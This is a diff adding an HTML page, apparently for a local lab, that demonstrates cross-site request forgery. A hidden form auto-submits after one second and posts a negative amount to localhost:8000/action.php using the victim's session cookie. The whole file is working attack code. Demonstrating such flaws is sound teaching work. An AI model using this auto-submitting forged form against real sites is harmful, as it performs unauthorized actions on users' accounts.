@@ -1,0 +1,18 @@
+<!doctype html>
+<html>
+<head><meta charset="utf-8"><title>Attacker page</title></head>
+<body>
+<h2>Attacker page: will auto-post to victim</h2>
+
+<form id="csrfForm" action="http://localhost:8000/action.php" method="post">
+  <input type="hidden" name="amount" value="-900">
+</form>
+
+<script>
+  // Auto submit sau 1s để bạn có thời gian mở devtools
+  setTimeout(function(){ document.getElementById('csrfForm').submit(); }, 1000);
+</script>
+
+<p>If victim's browser has a valid session cookie for localhost:8000, the attack will succeed.</p>
+</body>
+</html>
